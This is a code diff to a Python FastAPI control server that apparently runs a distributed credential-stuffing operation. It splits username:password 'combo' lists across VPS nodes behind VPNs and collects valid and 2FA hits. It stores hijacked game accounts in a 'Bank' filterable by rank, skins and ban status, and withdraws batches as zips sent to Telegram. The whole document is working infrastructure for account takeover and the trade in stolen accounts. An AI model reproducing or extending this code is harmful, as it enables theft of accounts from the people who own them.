-        jobs = await db.list_jobs(limit=500)
+        jobs = await db.list_jobs(limit=2000)
         job_folder_map = {j["job_id"]: (j.get("filename") or j["job_id"]) for j in jobs}
         for n in nodes:
             if n.get("effective_state") in ("RUNNING", "ROTATING", "STARTING"):
@@ -2486,7 +2744,13 @@ def create_app(
                 if run_jid and _canon_folder_name(run_jid, job_folder_map) == fd:
                     raise HTTPException(status_code=409, detail=f"Output folder '{fd}' is in use by running node {n['vps_id']}")
 
-        matched_jids: set[str] = {fd} | {j["job_id"] for j in jobs if _canon_folder_name(j["job_id"], job_folder_map) == fd or j["job_id"] == fd}
+        matched_jids: set[str] = {fd}
+        for j in jobs:
+            if _canon_folder_name(j["job_id"], job_folder_map) == fd or j["job_id"] == fd:
+                matched_jids.add(j["job_id"])
+            pv_map = (j.get("config") or {}).get("per_vps_filenames") or {}
+            if any(_canon_folder_name(os.path.splitext(v)[0], {}) == fd for v in pv_map.values() if v):
+                matched_jids.add(j["job_id"])
 
         def _strip_zip_target(zp: str, archive_mode: bool) -> bool:
             try:
@@ -2561,6 +2825,779 @@ def create_app(
         ]
         return {"ok": True, "folder": fd, "filename": fname, "modified_zips": mod_zips, "deleted_hits": deleted_hits, "queued": queued}
 
+    def _validate_bank_filters(collector_buckets: list[str], rank_groups: list[str], rank_basis: str) -> tuple[list[str], list[str], str]:
+        cb = [c for c in dict.fromkeys(collector_buckets or ()) if c]
+        bad_c = [c for c in cb if c not in COLLECTOR_BUCKET_SET]
+        if bad_c:
+            raise HTTPException(status_code=422, detail=f"Invalid collector bucket(s): {', '.join(bad_c)}")
+        rg = [r for r in dict.fromkeys(rank_groups or ()) if r]
+        bad_r = [r for r in rg if r not in RANK_GROUPS]
+        if bad_r:
+            raise HTTPException(status_code=422, detail=f"Invalid rank group(s): {', '.join(bad_r)}")
+        basis = "max" if str(rank_basis or "now").lower() == "max" else "now"
+        return cb, rg, basis
+
+    async def _strip_keys_from_server_zips(rm_keys: set[str]) -> int:
+        if not rm_keys:
+            return 0
+
+        def _strip_zip(zp: str, archive_mode: bool) -> bool:
+            try:
+                with open(zp, "rb") as f:
+                    checker = _is_allowed_archive_entry if archive_mode else _is_allowed_output_entry
+                    parsed = _validate_and_read_output_zip(f.read(), entry_checker=checker)
+            except Exception:
+                return False
+            kept: dict[str, str] = {}
+            changed = False
+            for k, v in parsed.items():
+                rel = k.split("/", 1)[1] if archive_mode else k
+                if rel == "hit_valid.txt":
+                    out_lines = []
+                    for ln in v.splitlines():
+                        s = ln.strip()
+                        if not s:
+                            continue
+                        pair = _extract_upas_pair("hit_valid.txt", s)
+                        nk = f"{pair[0].lower()}:{pair[1]}" if pair and pair[1] else ""
+                        if nk and nk in rm_keys:
+                            changed = True
+                            continue
+                        out_lines.append(s)
+                    if out_lines:
+                        kept[k] = "\n".join(out_lines) + "\n"
+                    elif v.strip():
+                        changed = True
+                elif rel == "full_info_upas_valid.txt" or rel.startswith("full_info_by_collector/"):
+                    out_cards = []
+                    for card in _split_full_cards(v):
+                        up = extract_upas_from_card(card)
+                        if up and up[0] in rm_keys:
+                            changed = True
+                            continue
+                        out_cards.append(card)
+                    if out_cards:
+                        kept[k] = f"\n\n{_CARD_SEP}\n\n".join(out_cards) + f"\n\n{_CARD_SEP}\n"
+                    elif v.strip():
+                        changed = True
+                else:
+                    kept[k] = v
+            if not changed:
+                return False
+            if not kept:
+                with contextlib.suppress(OSError):
+                    os.remove(zp)
+                return True
+            buf = io.BytesIO()
+            with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                for rel, content in kept.items():
+                    zf.writestr(rel, content.encode("utf-8"))
+            _write_bytes_atomic(zp, buf.getvalue())
+            return True
+
+        mod = 0
+        vdir = os.path.join(base_data, "vps_outputs")
+        if os.path.isdir(vdir):
+            for fn in sorted(os.listdir(vdir)):
+                if not fn.endswith(".zip"):
+                    continue
+                vid_fn = fn[:-4]
+                async with _get_job_lock(f"arc_{vid_fn}"):
+                    if await asyncio.to_thread(_strip_zip, os.path.join(vdir, fn), True):
+                        mod += 1
+        jroot = os.path.join(base_data, "jobs")
+        if os.path.isdir(jroot):
+            for jid in sorted(os.listdir(jroot)):
+                od = os.path.join(jroot, jid, "outputs")
+                if not os.path.isdir(od):
+                    continue
+                async with _get_job_lock(jid):
+                    for fn in sorted(os.listdir(od)):
+                        if fn.endswith(".zip") and await asyncio.to_thread(_strip_zip, os.path.join(od, fn), False):
+                            mod += 1
+        return mod
+
+    def _build_bank_backup_zip_sync(
+        items: list[dict], summary: dict, otp_lines: list[str], synced_vps: list[str], *, slim_for_tg: bool = False
+    ) -> tuple[str, bytes, dict]:
+        ts = time.strftime("%Y%m%d_%H%M%S", time.gmtime())
+        zip_name = f"bank_backup_{ts}.zip"
+        valid_lines = [str(r.get("hit_line") or r.get("upas") or "").strip() for r in items if (r.get("hit_line") or r.get("upas"))]
+        full_cards = [str(r["full_card"]).strip() for r in items if str(r.get("full_card") or "").strip()]
+        by_col: dict[str, list[str]] = {}
+        for r in items:
+            fc = str(r.get("full_card") or "").strip()
+            cb = str(r.get("collector_bucket") or "")
+            if fc and cb and cb != "99_basic_valid.txt":
+                by_col.setdefault(cb, []).append(fc)
+
+        summary_rows = [
+            f"Backup Timestamp : {ts} UTC",
+            f"VPS Synced       : {', '.join(synced_vps) or '-'}",
+            f"Total Bank Valid : {summary['total']}",
+            f"With Full Info   : {summary['full_info_count']}",
+            f"Unbind Clean 2FA : {summary['unbind_clean_count']}",
+            f"2FA / OTP        : {len(otp_lines)}",
+            "",
+            "Collector Tiers:",
+        ]
+        for c in summary["collectors"]:
+            if c["count"] > 0:
+                summary_rows.append(f"  - {c['label']}: {c['count']}")
+        summary_rows.append("")
+        summary_rows.append(f"Rank ({summary['rank_basis'].upper()}):")
+        for rk in summary["ranks"]:
+            if rk["count"] > 0:
+                summary_rows.append(f"  - {rk['rank']}: {rk['count']}")
+
+        def _pack(include_by_collector: bool) -> bytes:
+            buf = io.BytesIO()
+            with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                zf.writestr("summary.txt", ("\n".join(summary_rows) + "\n").encode("utf-8"))
+                if valid_lines:
+                    zf.writestr("hit_valid.txt", ("\n".join(valid_lines) + "\n").encode("utf-8"))
+                if full_cards:
+                    zf.writestr("full_info_upas_valid.txt", (f"\n\n{_CARD_SEP}\n\n".join(full_cards) + f"\n\n{_CARD_SEP}\n").encode("utf-8"))
+                if include_by_collector:
+                    for cb, cards in sorted(by_col.items()):
+                        zf.writestr(f"full_info_by_collector/{cb}", (f"\n\n{_CARD_SEP}\n\n".join(cards) + f"\n\n{_CARD_SEP}\n").encode("utf-8"))
+                if otp_lines:
+                    zf.writestr("hit_2fa.txt", ("\n".join(otp_lines) + "\n").encode("utf-8"))
+            return buf.getvalue()
+
+        zbytes = _pack(include_by_collector=True)
+        if slim_for_tg and len(zbytes) > 48 * 1024 * 1024 and by_col:
+            # Drop duplicate per-collector split copies when full zip exceeds Telegram's 49MB upload limit.
+            zbytes = _pack(include_by_collector=False)
+
+        counts = {
+            "hit_valid.txt": len(valid_lines),
+            "hit_2fa.txt": len(otp_lines),
+            "invalid.txt": 0,
+            "err.txt": 0,
+            "full_info": len(full_cards),
+        }
+        return zip_name, zbytes, counts
+
+    @app.post("/api/v1/bank/sync-backup", dependencies=[Depends(require_ui_auth)])
+    async def bank_sync_and_backup(body: BankSyncBackupBody):
+        nodes, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s)
+        by_id = {n["vps_id"]: n for n in nodes}
+        if body.vps_ids:
+            targets = list(dict.fromkeys(_validate_safe_id(v, "vps_id") for v in body.vps_ids))
+            unknown = [v for v in targets if v not in by_id]
+            if unknown:
+                raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
+        else:
+            targets = [n["vps_id"] for n in nodes]
+
+        wait_pairs: list[tuple[str, str, asyncio.Event]] = []
+        queued = []
+        for vid in targets:
+            if vid in hub.agent_sockets:
+                ev = asyncio.Event()
+                cmd = await _push_command_to_node(vid, "COLLECT_OUTPUTS", {}, ack_event=ev)
+                if vid in hub.agent_sockets:
+                    wait_pairs.append((vid, cmd["cmd_id"], ev))
+                else:
+                    pending_cmd_acks.pop(cmd["cmd_id"], None)
+                queued.append(cmd)
+
+        timed_out_vps: list[str] = []
+        if wait_pairs:
+            wait_tasks = [asyncio.create_task(ev.wait()) for _, _, ev in wait_pairs]
+            try:
+                await asyncio.wait_for(asyncio.gather(*wait_tasks), timeout=float(body.timeout_s))
+            except asyncio.TimeoutError:
+                timed_out_vps = [vid for vid, _, ev in wait_pairs if not ev.is_set()]
+            finally:
+                for t in wait_tasks:
+                    if not t.done():
+                        t.cancel()
+                for _, cid, _ in wait_pairs:
+                    pending_cmd_acks.pop(cid, None)
+
+        async with bank_lock:
+            bank_state["cleared"] = False
+            ingest_res = await _sync_all_outputs_into_bank()
+            items, _ = await db.query_bank_items(limit=0)
+            summary = await db.query_bank_summary(rank_basis="now")
+            _, folders, folder_lines, _ = await _collect_merged_outputs(None)
+            otp_seen: set[str] = set()
+            otp_lines: list[str] = []
+            for fd in folders:
+                for ln in (folder_lines.get(fd) or {}).get("hit_2fa.txt") or ():
+                    if ln not in otp_seen:
+                        otp_seen.add(ln)
+                        otp_lines.append(ln)
+            zip_name, zbytes, counts = await asyncio.to_thread(
+                _build_bank_backup_zip_sync, items, summary, otp_lines, [q["vps_id"] for q in queued], slim_for_tg=body.send_telegram
+            )
+
+        tg_sent = False
+        tg_error = ""
+        if body.send_telegram:
+            try:
+                await _send_zip_to_telegram(zip_name, zbytes, counts)
+                tg_sent = True
+            except HTTPException as exc:
+                tg_error = str(exc.detail)
+        await hub.broadcast_ui({"type": "bank_updated"})
+        return {
+            "ok": True,
+            "queued_vps": [q["vps_id"] for q in queued],
+            "timed_out_vps": timed_out_vps,
+            "ingest": ingest_res,
+            "summary": summary,
+            "zip_name": zip_name,
+            "zip_bytes": len(zbytes),
+            "tg_sent": tg_sent,
+            "tg_error": tg_error,
+        }
+
+    @app.get("/api/v1/bank/summary", dependencies=[Depends(require_ui_auth)])
+    async def get_bank_summary(rank_basis: str = Query(default="now"), sync: bool = Query(default=False)):
+        basis = "max" if str(rank_basis).lower() == "max" else "now"
+        async with bank_lock:
+            cur = await db.query_bank_summary(rank_basis=basis)
+            if sync or (not bank_state["cleared"] and cur["total"] == 0 and cur["withdrawn_count"] == 0):
+                await _sync_all_outputs_into_bank()
+                cur = await db.query_bank_summary(rank_basis=basis)
+        return cur
+
+    @app.get("/api/v1/bank/items", dependencies=[Depends(require_ui_auth)])
+    async def list_bank_items(
+        collector: str = Query(default=""),
+        rank: str = Query(default=""),
+        rank_basis: str = Query(default="now"),
+        min_skins: int = Query(default=0, ge=0),
+        require_full_info: bool = Query(default=False),
+        unbind_only: bool = Query(default=False),
+        not_banned_only: bool = Query(default=False),
+        search: str = Query(default=""),
+        limit: int = Query(default=100, ge=1, le=500),
+        offset: int = Query(default=0, ge=0),
+    ):
+        c_list = [x.strip() for x in collector.split(",") if x.strip()] if collector else []
+        r_list = [x.strip() for x in rank.split(",") if x.strip()] if rank else []
+        cb, rg, basis = _validate_bank_filters(c_list, r_list, rank_basis)
+        rows, total = await db.query_bank_items(
+            collector_buckets=cb or None,
+            rank_groups=rg or None,
+            rank_basis=basis,
+            min_skins=min_skins,
+            require_full_info=require_full_info,
+            unbind_only=unbind_only,
+            not_banned_only=not_banned_only,
+            search=search,
+            limit=limit,
+            offset=offset,
+        )
+        items = [
+            {
+                "norm_key": r["norm_key"],
+                "upas": r["upas"],
+                "collector_bucket": r["collector_bucket"],
+                "collector_raw": r["collector_raw"],
+                "rank_now": r["rank_now"] or r["rank_now_group"],
+                "rank_now_group": r["rank_now_group"],
+                "rank_max": r["rank_max"] or r["rank_max_group"],
+                "rank_max_group": r["rank_max_group"],
+                "skin_count": r["skin_count"],
+                "nick": r["nick"],
+                "role_id": r["role_id"],
+                "fa_active": bool(r["fa_active"]),
+                "unbind_clean": bool(r["unbind_clean"]),
+                "not_banned": bool(r["not_banned"]),
+                "has_full_card": bool(r["full_card"]),
+                "full_card": r["full_card"],
+                "source_folder": r["source_folder"],
+            }
+            for r in rows
+        ]
+        return {"total": total, "items": items, "rank_basis": basis}
+
+    @app.post("/api/v1/bank/withdraw", dependencies=[Depends(require_ui_auth)])
+    async def withdraw_from_bank(body: BankWithdrawBody):
+        fmt = (body.format or "zip").strip().lower()
+        if fmt not in ("zip", "telegram"):
+            raise HTTPException(status_code=400, detail="format must be 'zip' or 'telegram'")
+        cb, rg, basis = _validate_bank_filters(body.collector_buckets, body.rank_groups, body.rank_basis)
+        rows: list[dict] = []
+        rm_keys: list[str] = []
+        async with bank_lock:
+            fetch_lim = 0 if body.limit <= 0 else (body.limit + len(in_flight_withdraw))
+            all_rows, total_matching = await db.query_bank_items(
+                collector_buckets=cb or None,
+                rank_groups=rg or None,
+                rank_basis=basis,
+                min_skins=body.min_skins,
+                require_full_info=body.require_full_info,
+                unbind_only=body.unbind_only,
+                not_banned_only=body.not_banned_only,
+                search=body.search,
+                limit=fetch_lim,
+                offset=0,
+            )
+            rows = [r for r in all_rows if r["norm_key"] not in in_flight_withdraw]
+            if body.limit > 0:
+                rows = rows[: body.limit]
+            avail_matching = max(0, total_matching - len(in_flight_withdraw & {r["norm_key"] for r in all_rows}))
+            if body.dry_run:
+                return {
+                    "ok": True,
+                    "dry_run": True,
+                    "count": len(rows),
+                    "total_matching": avail_matching,
+                    "with_full_info": sum(1 for r in rows if r.get("full_card")),
+                    "sample": [
+                        {"upas": r["upas"], "collector": r["collector_raw"], "rank_now": r["rank_now_group"], "skin_count": r["skin_count"]}
+                        for r in rows[:15]
+                    ],
+                }
+            if not rows:
+                raise HTTPException(status_code=404, detail="No matching accounts available in Bank")
+            rm_keys = [r["norm_key"] for r in rows]
+            in_flight_withdraw.update(rm_keys)
+
+        ts = time.strftime("%Y%m%d_%H%M%S", time.gmtime())
+        tag = f"bank_take_{len(rows)}_{ts}"
+        upas_lines = [str(r["upas"]).strip() for r in rows if str(r.get("upas") or "").strip()]
+        full_cards = [str(r["full_card"]).strip() for r in rows if str(r.get("full_card") or "").strip()]
+
+        def _pack_withdraw_zip() -> tuple[str, bytes]:
+            buf = io.BytesIO()
+            with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                if upas_lines:
+                    zf.writestr(f"upas_{len(rows)}_{ts}.txt", ("\n".join(upas_lines) + "\n").encode("utf-8"))
+                if full_cards:
+                    zf.writestr(
+                        f"full_info_{len(full_cards)}_{ts}.txt",
+                        (f"\n\n{_CARD_SEP}\n\n".join(full_cards) + f"\n\n{_CARD_SEP}\n").encode("utf-8"),
+                    )
+                summary = [
+                    f"Bank Withdraw : {tag}",
+                    f"Accounts Taken: {len(rows)}",
+                    f"Full Info Cards: {len(full_cards)}",
+                    f"Collectors    : {', '.join(cb) if cb else 'ALL'}",
+                    f"Ranks ({basis}): {', '.join(rg) if rg else 'ALL'}",
+                ]
+                zf.writestr("summary.txt", ("\n".join(summary) + "\n").encode("utf-8"))
+            return f"{tag}.zip", buf.getvalue()
+
+        try:
+            zip_name, zbytes = await asyncio.to_thread(_pack_withdraw_zip)
+            if fmt == "telegram":
+                await _send_zip_to_telegram(
+                    zip_name,
+                    zbytes,
+                    {"hit_valid.txt": len(upas_lines), "hit_2fa.txt": 0, "invalid.txt": 0, "err.txt": 0},
+                )
+            async with bank_lock:
+                deleted_bank = await db.withdraw_bank_items(rm_keys, batch_tag=tag)
+                deleted_hits = await db.delete_hits_by_account_keys(rm_keys, hit_type="VALID")
+                mod_zips = await _strip_keys_from_server_zips(set(rm_keys))
+        finally:
+            async with bank_lock:
+                in_flight_withdraw.difference_update(rm_keys)
+
+        await hub.broadcast_ui({"type": "bank_updated"})
+        if fmt == "telegram":
+            return {
+                "ok": True,
+                "tg_sent": True,
+                "zip_name": zip_name,
+                "taken": len(rows),
+                "full_info": len(full_cards),
+                "deleted_bank": deleted_bank,
+                "deleted_hits": deleted_hits,
+                "modified_zips": mod_zips,
+            }
+        return Response(
+            zbytes,
+            media_type="application/zip",
+            headers={
+                "Content-Disposition": f'attachment; filename="{zip_name}"',
+                "X-Bank-Withdrawn-Count": str(len(rows)),
+                "X-Bank-Full-Count": str(len(full_cards)),
+            },
+        )
+
+    @app.post("/api/v1/bank/recheck", dependencies=[Depends(require_ui_auth)])
+    async def recheck_bank_hits(body: BankRecheckBody):
+        preset = (body.preset or "amateur_to_world").strip().lower()
+        if preset not in ("amateur_to_world", "all", "custom"):
+            raise HTTPException(status_code=400, detail="preset must be 'amateur_to_world', 'all', or 'custom'")
+        src = (body.source or "bank").strip().lower()
+        if src not in ("bank", "outputs"):
+            raise HTTPException(status_code=400, detail="source must be 'bank' or 'outputs'")
+
+        if not body.dry_run:
+            _validate_checker_args(body.args)
+            w_raw = str(body.workers or "auto").strip().lower()
+            if w_raw not in ("0", "auto", "") and (not w_raw.isdigit() or not (1 <= int(w_raw) <= 30)):
+                raise HTTPException(status_code=400, detail="workers must be 'auto' or 1..30")
+            targets = list(dict.fromkeys(_validate_safe_id(v, "vps_id") for v in body.vps_ids))
+            if not targets:
+                raise HTTPException(status_code=400, detail="Check at least 1 VPS in the table")
+            nodes_chk, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s)
+            known_ids = {n["vps_id"] for n in nodes_chk}
+            unknown = [v for v in targets if v not in known_ids]
+            if unknown:
+                raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
+        else:
+            targets = []
+
+        cb_in, rg_in, basis = _validate_bank_filters(body.collector_buckets, body.rank_groups, body.rank_basis)
+        if preset == "amateur_to_world":
+            buckets = list(AMATEUR_TO_WORLD_BUCKETS)
+            rg: list[str] = []
+            min_skins = 0
+            req_full = False
+            unbind_only = False
+            not_banned_only = False
+            q_search = ""
+            scope_slug = "amt_wld"
+        elif preset == "all":
+            buckets = []
+            rg = []
+            min_skins = 0
+            req_full = False
+            unbind_only = False
+            not_banned_only = False
+            q_search = ""
+            scope_slug = "all"
+        else:
+            buckets = cb_in
+            rg = rg_in
+            min_skins = body.min_skins
+            req_full = body.require_full_info
+            unbind_only = body.unbind_only
+            not_banned_only = body.not_banned_only
+            q_search = body.search
+            scope_slug = "custom"
+
+        if src == "bank":
+            async with bank_lock:
+                if not bank_state["cleared"]:
+                    await _sync_all_outputs_into_bank()
+                rows, _ = await db.query_bank_items(
+                    collector_buckets=buckets or None,
+                    rank_groups=rg or None,
+                    rank_basis=basis,
+                    min_skins=min_skins,
+                    require_full_info=req_full,
+                    unbind_only=unbind_only,
+                    not_banned_only=not_banned_only,
+                    search=q_search,
+                    limit=0,
+                )
+        else:
+            _, folders, folder_lines, folder_cards = await _collect_merged_outputs(None)
+
+            def _scan_outputs() -> list[dict]:
+                merged_map: dict[str, dict] = {}
+                ordered_fds = [f for f in folders if not f.startswith(("rc_", "recheck_"))] + [f for f in folders if f.startswith(("rc_", "recheck_"))]
+                for fd in ordered_fds:
+                    is_rc = fd.startswith(("rc_", "recheck_"))
+                    fl = folder_lines.get(fd) or {}
+                    fc = folder_cards.get(fd) or {}
+                    for ln in fl.get("hit_valid.txt") or ():
+                        r = parse_hit_valid_line(ln, source_folder=fd)
+                        if r:
+                            merged_map[r["norm_key"]] = merge_bank_records(merged_map.get(r["norm_key"]), r, prefer_newer=is_rc)
+                    for card in fc.get("full_info_upas_valid.txt") or ():
+                        r = parse_full_card(card, source_folder=fd)
+                        if r:
+                            merged_map[r["norm_key"]] = merge_bank_records(merged_map.get(r["norm_key"]), r, prefer_newer=is_rc)
+                    for rel, cards in fc.items():
+                        if rel.startswith("full_info_by_collector/"):
+                            for card in cards:
+                                r = parse_full_card(card, fallback_bucket=rel, source_folder=fd)
+                                if r:
+                                    merged_map[r["norm_key"]] = merge_bank_records(merged_map.get(r["norm_key"]), r, prefer_newer=is_rc)
+                b_set = set(buckets) if buckets else None
+                r_set = set(rg) if rg else None
+                s_low = q_search.strip().lower()
+                out_rows = []
+                for rec in merged_map.values():
+                    if b_set and rec.get("collector_bucket") not in b_set:
+                        continue
+                    r_val = rec.get("rank_max_group") if basis == "max" else rec.get("rank_now_group")
+                    if r_set and r_val not in r_set:
+                        continue
+                    if min_skins > 0 and int(rec.get("skin_count") or 0) < min_skins:
+                        continue
+                    if req_full and not rec.get("full_card"):
+                        continue
+                    if unbind_only and not rec.get("unbind_clean"):
+                        continue
+                    if not_banned_only and not rec.get("not_banned", 1):
+                        continue
+                    if s_low and not any(s_low in str(rec.get(k) or "").lower() for k in ("upas", "nick", "role_id", "rank_now", "collector_raw", "source_folder")):
+                        continue
+                    out_rows.append(rec)
+                out_rows.sort(key=lambda x: (x.get("collector_bucket", "99"), -int(x.get("skin_count") or 0)))
+                return out_rows
+
+            rows = await asyncio.to_thread(_scan_outputs)
+
+        combos = extract_recheck_combos([str(r.get("upas") or "") for r in rows], fname="upas")
+        ts_short = time.strftime("%m%d_%H%M%S", time.gmtime())
+        stem = f"rc_{scope_slug}_{ts_short}"[:36]
+        fname = f"{stem}.txt"
+
+        if body.dry_run:
+            return {
+                "ok": True,
+                "dry_run": True,
+                "count": len(combos),
+                "scope": scope_slug,
+                "filename": fname,
+                "output_name": stem,
+                "preview": combos[:25],
+            }
+        if not combos:
+            raise HTTPException(status_code=400, detail="No valid accounts match this recheck filter")
+
+        _, save_fp = _safe_files_subdir_path("files", fname)
+        if os.path.exists(save_fp):
+            stem = f"{stem[:31]}_{secrets.token_hex(2)}"
+            fname = f"{stem}.txt"
+            _, save_fp = _safe_files_subdir_path("files", fname)
+
+        job_res = await _dispatch_job_internal(
+            JobDispatchBody(
+                vps_ids=targets,
+                mode="split",
+                split_strategy=body.split_strategy,
+                combo_text="\n".join(combos),
+                args=body.args,
+                workers=body.workers,
+                two_tab=body.two_tab,
+                filename=fname,
+                distribute_vpn=body.distribute_vpn,
+                vpn_folders=body.vpn_folders,
+            )
+        )
+        await asyncio.to_thread(_write_bytes_atomic, save_fp, ("\n".join(combos) + "\n").encode("utf-8"))
+        if src == "outputs":
+            norm_keys = [f"{c.split(':', 1)[0].lower()}:{c.split(':', 1)[1]}" for c in combos if ":" in c]
+            async with bank_lock:
+                bank_state["cleared"] = False
+                await db.unmark_withdrawn(norm_keys)
+        return {
+            "ok": True,
+            "count": len(combos),
+            "filename": fname,
+            "output_name": stem,
+            "job": job_res,
+        }
+
+    @app.delete("/api/v1/bank", dependencies=[Depends(require_ui_auth)])
+    async def clear_bank_endpoint(include_withdrawn: bool = Query(default=False)):
+        async with bank_lock:
+            bank_state["cleared"] = True
+            res = await db.clear_bank_data(clear_withdrawn=include_withdrawn)
+        await hub.broadcast_ui({"type": "bank_updated"})
+        return {"ok": True, **res}
+
+    @app.post("/api/v1/files/inspect", dependencies=[Depends(require_ui_auth)])
+    async def inspect_server_file(filename: str = Query(...), search: str = Query(default=""), save_clean_as: str = Query(default=""), save_unchecked_as: str = Query(default="")):
+        fname, fp = _safe_files_subdir_path("files", filename)
+        if not os.path.isfile(fp):
+            raise HTTPException(status_code=404, detail="File not found")
+        raw_text = await asyncio.to_thread(lambda: open(fp, "r", encoding="utf-8", errors="ignore").read())
+        _, folders, folder_lines, _ = await _collect_merged_outputs(None)
+        withdrawn_keys = await db.list_withdrawn_keys()
+
+        def _analyze() -> dict:
+            known_valid: set[str] = set(withdrawn_keys)
+            known_otp: set[str] = set()
+            known_invalid: set[str] = set()
+            for fd in folders:
+                fl = folder_lines.get(fd) or {}
+                known_valid |= extract_done_keys_from_texts({"hit_valid.txt": "\n".join(fl.get("hit_valid.txt") or ())})
+                known_otp |= extract_done_keys_from_texts({"hit_2fa.txt": "\n".join(fl.get("hit_2fa.txt") or ())})
+                known_invalid |= extract_done_keys_from_texts({"invalid.txt": "\n".join(fl.get("invalid.txt") or ())})
+            all_known = known_valid | known_otp | known_invalid
+
+            raw_lines = raw_text.splitlines()
+            non_empty = [ln.strip() for ln in raw_lines if ln.strip() and not ln.strip().startswith("#")]
+            seen: set[str] = set()
+            cleaned: list[str] = []
+            malformed = 0
+            duplicates = 0
+            overlap_valid = 0
+            overlap_otp = 0
+            overlap_invalid = 0
+            unchecked: list[str] = []
+            q_low = search.strip().lower()
+            matches: list[str] = []
+            for s in non_empty:
+                if q_low and q_low in s.lower() and len(matches) < 100:
+                    matches.append(s)
+                if ":" not in s:
+                    malformed += 1
+                    continue
+                u, p = s.split(":", 1)
+                cu_s, cp_s = u.strip(), p.strip()
+                if not cu_s or not cp_s:
+                    malformed += 1
+                    continue
+                nk = f"{cu_s.lower()}:{cp_s}"
+                if nk in seen:
+                    duplicates += 1
+                    continue
+                seen.add(nk)
+                canon = f"{cu_s}:{cp_s}"
+                cleaned.append(canon)
+                if nk in known_valid:
+                    overlap_valid += 1
+                elif nk in known_otp:
+                    overlap_otp += 1
+                elif nk in known_invalid:
+                    overlap_invalid += 1
+                if nk not in all_known:
+                    unchecked.append(canon)
+            return {
+                "filename": fname,
+                "total_non_empty": len(non_empty),
+                "unique_valid_format": len(cleaned),
+                "malformed": malformed,
+                "duplicates": duplicates,
+                "overlap_valid": overlap_valid,
+                "overlap_otp": overlap_otp,
+                "overlap_invalid": overlap_invalid,
+                "unchecked_count": len(unchecked),
+                "matches": matches,
+                "_cleaned": cleaned,
+                "_unchecked": unchecked,
+            }
+
+        res = await asyncio.to_thread(_analyze)
+        cleaned_list = res.pop("_cleaned")
+        unchecked_list = res.pop("_unchecked")
+        if save_clean_as.strip():
+            cname, cfp = _safe_files_subdir_path("files", save_clean_as, allow_add_ext=True)
+            await asyncio.to_thread(_write_bytes_atomic, cfp, ("\n".join(cleaned_list) + ("\n" if cleaned_list else "")).encode("utf-8"))
+            res["saved_clean"] = cname
+        if save_unchecked_as.strip():
+            uname, ufp = _safe_files_subdir_path("files", save_unchecked_as, allow_add_ext=True)
+            await asyncio.to_thread(_write_bytes_atomic, ufp, ("\n".join(unchecked_list) + ("\n" if unchecked_list else "")).encode("utf-8"))
+            res["saved_unchecked"] = uname
+        return {"ok": True, **res}
+
+    @app.post("/api/v1/files/server/split-push", dependencies=[Depends(require_ui_auth)])
+    async def split_push_server_file(body: ServerFileSplitPushBody):
+        fname, fp = _safe_files_subdir_path("files", body.filename)
+        if not os.path.isfile(fp):
+            raise HTTPException(status_code=404, detail="Server file not found")
+        dedup_ids = list(dict.fromkeys(_validate_safe_id(v, "vps_id") for v in body.vps_ids))
+        if not dedup_ids:
+            raise HTTPException(status_code=400, detail="No VPS selected")
+        nodes, _ = await db.list_nodes(offline_after_s=offline_s, stall_after_s=stall_s)
+        by_id = {n["vps_id"]: n for n in nodes}
+        unknown = [v for v in dedup_ids if v not in by_id]
+        if unknown:
+            raise HTTPException(status_code=404, detail=f"Unknown VPS IDs: {', '.join(unknown)}")
+        raw_text = await asyncio.to_thread(lambda: open(fp, "r", encoding="utf-8", errors="ignore").read())
+        lines = clean_combos(raw_text)
+        if not lines:
+            raise HTTPException(status_code=400, detail="Server file has no valid combos")
+        weights = {
+            vid: (1 if body.split_strategy == "even" else int((by_id.get(vid) or {}).get("default_workers") or 4))
+            for vid in dedup_ids
+        }
+        assignments = split_combos(lines, weights)
+        base_stem = re.sub(r"[^A-Za-z0-9._-]+", "_", os.path.splitext(fname)[0]).strip("._-")[:32] or "split"
+        pfx = re.sub(r"[^A-Za-z0-9._-]+", "_", body.target_prefix.strip()).strip("._-")[:20] if body.target_prefix.strip() else base_stem
+        if body.run_now:
+            per_vps_combos = {vid: "\n".join(assignments[vid]) + "\n" for vid in dedup_ids if assignments.get(vid)}
+            return await _dispatch_job_internal(
+                JobDispatchBody(
+                    vps_ids=list(per_vps_combos.keys()),
+                    mode="per_vps",
+                    per_vps_combos=per_vps_combos,
+                    args=body.args,
+                    workers=body.workers,
+                    two_tab=body.two_tab,
+                    filename=fname,
+                    distribute_vpn=body.distribute_vpn,
+                    vpn_folders=body.vpn_folders,
+                )
+            )
+        await asyncio.to_thread(_cleanup_old_staged)
+        staged_plan: list[tuple[str, str, str, list[str]]] = []
+        for vid in dedup_ids:
+            chunk = assignments.get(vid) or []
+            if not chunk:
+                continue
+            target_fn = _safe_txt_filename(f"{pfx}_{vid}.txt")
+            staged_fn = _make_staged_name(target_fn)
+            _, sfp = _safe_files_subdir_path("staged_uploads", staged_fn)
+            staged_plan.append((vid, target_fn, staged_fn, chunk))
+            await asyncio.to_thread(_write_bytes_atomic, sfp, ("\n".join(chunk) + "\n").encode("utf-8"))
+        queued = []
+        counts = {}
+        for vid, target_fn, staged_fn, chunk in staged_plan:
+            cmd = await _push_command_to_node(
+                vid,
+                "PUT_FILE",
+                {"scope": "input", "path": target_fn, "file_url": f"/api/v1/agent/staged/{staged_fn}", "overwrite": body.overwrite},
+            )
+            queued.append(cmd)
+            counts[vid] = len(chunk)
+        return {"ok": True, "filename": fname, "total_lines": len(lines), "counts": counts, "queued": queued}
+
+    @app.post("/api/v1/files/server/merge", dependencies=[Depends(require_ui_auth)])
+    async def merge_or_subtract_server_files(body: ServerFilesMergeBody):
+        mode = (body.mode or "merge").strip().lower()
+        if mode not in ("merge", "subtract"):
+            raise HTTPException(status_code=400, detail="mode must be 'merge' or 'subtract'")
+        if len(body.filenames) < 2:
+            raise HTTPException(status_code=400, detail="Select at least 2 files")
+        paths = [_safe_files_subdir_path("files", fn) for fn in body.filenames]
+        for fn, fp in paths:
+            if not os.path.isfile(fp):
+                raise HTTPException(status_code=404, detail=f"File not found: {fn}")
+        out_name, out_fp = _safe_files_subdir_path("files", body.output_name, allow_add_ext=True)
+
